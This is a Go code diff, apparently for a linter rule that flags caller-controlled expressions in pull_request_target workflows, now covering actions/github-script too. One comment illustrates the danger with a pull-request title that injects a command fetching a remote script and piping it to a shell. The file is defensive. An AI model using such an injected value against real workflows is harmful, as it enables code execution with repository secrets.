@@ -19,12 +19,14 @@ const pullRequestTarget = "pull_request_target"
 // with a quoted event name, the one form a workflow here selects an event by.
 var eventNameTest = regexp.MustCompile(`github\.event_name\s*==\s*['"]([A-Za-z_]+)['"]`)
 
-// callerExpression matches a ${{ }} expression that reads a value the caller
-// of a run chooses: a dispatch input, anything of the event payload (a pull
-// request's title, body and branch among it), or the head branch's name.
-// github.event_name is none of them, and the \b after github.event keeps it
-// out.
-var callerExpression = regexp.MustCompile(`\$\{\{[^}]*?\b(inputs|github\.event|github\.head_ref)\b`)
+// expressionSpace is the white space an expression may carry between its
+// tokens.
+const expressionSpace = " \t\r\n"
+
+// githubScript is the action whose script: input GitHub substitutes
+// expressions into before it runs the result as JavaScript, the one input of a
+// step's with: the rule reads beside run:.
+const githubScript = "actions/github-script"
 
 // checkTriggers holds a workflow to the events it is triggered by (rule 9).
 //
@@ -41,12 +43,15 @@ var callerExpression = regexp.MustCompile(`\$\{\{[^}]*?\b(inputs|github\.event|g
 // read off the file without resolving a ref.
 //
 // The same write token is why such a workflow never writes a value its caller
-// chooses into a run: script as an expression. GitHub substitutes the
-// expression into the script before the shell reads it, so a pull request
-// titled `"; curl -s example.com/x | sh; #` would run as a command; passed through env:, the
-// value reaches the shell as a variable and is never parsed. actionlint flags
-// some of these expressions but not a dispatch input, so the rule names them
-// all.
+// chooses into a script as an expression: a step's run:, or the script: input
+// of actions/github-script. GitHub substitutes the expression into the script
+// before the shell or Node reads it, so a pull request titled
+// `"; curl -s example.com/x | sh; #` would run as a command; passed through
+// env:, the value reaches the script as a variable and is never parsed.
+// actionlint flags some of these expressions but not a dispatch input. The
+// rule reads each expression as written (see callerReferences): a caller value
+// that reaches it through another context, such as env, a step's outputs or a
+// matrix, is not followed, and no input of any other action is read.
 func checkTriggers(pathLabel string, doc map[string]any) []string {
 	events := workflowEvents(doc["on"])
 	jobs, _ := doc["jobs"].(map[string]any)
@@ -69,20 +74,187 @@ func checkTriggers(pathLabel string, doc map[string]any) []string {
 			if !events[pullRequestTarget] {
 				continue
 			}
-			if uses, _ := step["uses"].(string); isCheckout(uses) {
+			uses, _ := step["uses"].(string)
+			if isAction(uses, "actions/checkout") {
 				problems = append(problems, fmt.Sprintf("%s checks out code in a workflow triggered by %s, which runs "+
 					"with a write token and the repository's secrets on a fork's pull request; such a workflow reads "+
 					"only the event payload", stepWhere, pullRequestTarget))
 			}
-			script, _ := step["run"].(string)
-			for _, match := range callerExpression.FindAllStringSubmatch(script, -1) {
-				problems = append(problems, fmt.Sprintf("%s writes an expression reading %s into its run: script in a workflow "+
-					"triggered by %s, where the caller chooses the value and the shell would parse it as code; pass it "+
-					"through env: and read the variable", stepWhere, match[1], pullRequestTarget))
+			run, _ := step["run"].(string)
+			problems = append(problems, callerValuesInScript(stepWhere, "run: script", "the shell", run)...)
+			if isAction(uses, githubScript) {
+				with, _ := step["with"].(map[string]any)
+				script, _ := with["script"].(string)
+				problems = append(problems, callerValuesInScript(stepWhere, "script: input of "+githubScript,
+					"Node", script)...)
 			}
 		}
 	}
 	return problems
+}
+
+// callerValuesInScript reports each value a caller chooses that script takes
+// as an expression; sink names where the script is written and reader what
+// runs it.
+func callerValuesInScript(where, sink, reader, script string) []string {
+	var problems []string
+	for _, reference := range callerReferences(script) {
+		problems = append(problems, fmt.Sprintf("%s writes an expression reading %s into its %s in a workflow "+
+			"triggered by %s, where the caller chooses the value and %s would parse it as code; pass it "+
+			"through env: and read the variable", where, reference, sink, pullRequestTarget, reader))
+	}
+	return problems
+}
+
+// callerReferences returns, for each ${{ }} expression of script in order, the
+// values it reads that the caller of a run chooses, each named once per
+// expression: inputs (a dispatch input), github.event (the event payload, a
+// pull request's title, body and branch among it), github.head_ref (the head
+// branch's name), and github when the expression reads the whole context, as
+// toJSON(github) does, or indexes it by anything but a string literal.
+//
+// An expression is read up to the }} that closes it outside a string literal,
+// so a brace in a format() string neither ends it nor hides what follows; a
+// property is read in the dot form and the index form alike (github['event']),
+// in any letter case, since GitHub matches context and property names so.
+// github.event_name, github.event_path and every other property of github are
+// none of them.
+func callerReferences(script string) []string {
+	var references []string
+	for {
+		start := strings.Index(script, "${{")
+		if start < 0 {
+			return references
+		}
+		var body string
+		body, script = expressionBody(script[start+len("${{"):])
+		references = append(references, expressionCallerReferences(body)...)
+	}
+}
+
+// expressionBody splits text, which follows the ${{ of an expression, at the
+// }} that closes it outside a string literal, returning the expression and
+// what follows it. An expression never closed runs to the end of text.
+func expressionBody(text string) (body, rest string) {
+	for i := 0; i < len(text); {
+		switch {
+		case text[i] == '\'' || text[i] == '"':
+			i = skipLiteral(text, i)
+		case strings.HasPrefix(text[i:], "}}"):
+			return text[:i], text[i+len("}}"):]
+		default:
+			i++
+		}
+	}
+	return text, ""
+}
+
+// skipLiteral returns the index just past the string literal that opens at
+// text[start], or len(text) when it is never closed. GitHub escapes a quote
+// inside a literal by doubling it, which reads here as one literal closing and
+// the next opening, with the same end.
+func skipLiteral(text string, start int) int {
+	end := strings.IndexByte(text[start+1:], text[start])
+	if end < 0 {
+		return len(text)
+	}
+	return start + 1 + end + 1
+}
+
+// expressionCallerReferences returns the caller-chosen values one expression
+// body reads, as callerReferences names them. An identifier that follows a
+// dot is a property rather than a context, and is not read as one.
+func expressionCallerReferences(body string) []string {
+	var references []string
+	seen := map[string]bool{}
+	var previous byte
+	for i := 0; i < len(body); {
+		c := body[i]
+		switch {
+		case c == '\'' || c == '"':
+			i = skipLiteral(body, i)
+			previous = c
+		case isIdentifierByte(c):
+			end := identifierEnd(body, i)
+			if previous != '.' {
+				reference := callerRoot(strings.ToLower(body[i:end]), body[end:])
+				if reference != "" && !seen[reference] {
+					seen[reference] = true
+					references = append(references, reference)
+				}
+			}
+			previous = body[end-1]
+			i = end
+		case strings.IndexByte(expressionSpace, c) >= 0:
+			i++
+		default:
+			previous = c
+			i++
+		}
+	}
+	return references
+}
+
+// callerRoot names the caller-chosen value a context identifier reads, given
+// the text that follows it, or returns "" when it reads none.
+func callerRoot(context, after string) string {
+	switch context {
+	case "inputs":
+		return "inputs"
+	case "github":
+		property, named := firstProperty(after)
+		switch {
+		case !named:
+			return "github"
+		case property == "event":
+			return "github.event"
+		case property == "head_ref":
+			return "github.head_ref"
+		}
+	}
+	return ""
+}
+
+// firstProperty reads, lowered, the property a context is accessed by at the
+// start of after, in the dot form or the index form with a string literal. It
+// reports false when after accesses no property, so the expression reads the
+// whole context, or indexes it by anything but a string literal, so which
+// property it reads is not written in the expression.
+func firstProperty(after string) (string, bool) {
+	after = strings.TrimLeft(after, expressionSpace)
+	switch {
+	case strings.HasPrefix(after, "."):
+		after = strings.TrimLeft(after[1:], expressionSpace)
+		end := identifierEnd(after, 0)
+		return strings.ToLower(after[:end]), end > 0
+	case strings.HasPrefix(after, "["):
+		after = strings.TrimLeft(after[1:], expressionSpace)
+		if after == "" || (after[0] != '\'' && after[0] != '"') {
+			return "", false
+		}
+		closing := strings.IndexByte(after[1:], after[0])
+		if closing < 0 || !strings.HasPrefix(strings.TrimLeft(after[closing+2:], expressionSpace), "]") {
+			return "", false
+		}
+		return strings.ToLower(after[1 : closing+1]), true
+	}
+	return "", false
+}
+
+// identifierEnd returns the index just past the run of identifier bytes that
+// starts at text[start].
+func identifierEnd(text string, start int) int {
+	end := start
+	for end < len(text) && isIdentifierByte(text[end]) {
+		end++
+	}
+	return end
+}
+
+// isIdentifierByte reports whether c can be part of a context or property
+// name, which GitHub spells with letters, digits, underscores and hyphens.
+func isIdentifierByte(c byte) bool {
+	return c == '_' || c == '-' || ('a' <= c && c <= 'z') || ('A' <= c && c <= 'Z') || ('0' <= c && c <= '9')
 }
 
 // workflowEvents returns the events an on: key names, in any of the three
@@ -122,9 +294,9 @@ func untriggeredEvents(where string, condition any, events map[string]bool) []st
 	return problems
 }
 
-// isCheckout reports whether a step's uses: is actions/checkout at any
+// isAction reports whether a step's uses: is the action named by action at any
 // reference.
-func isCheckout(uses string) bool {
+func isAction(uses, action string) bool {
 	name, _, _ := strings.Cut(strings.TrimSpace(uses), "@")
-	return strings.EqualFold(name, "actions/checkout")
+	return strings.EqualFold(name, action)
 }
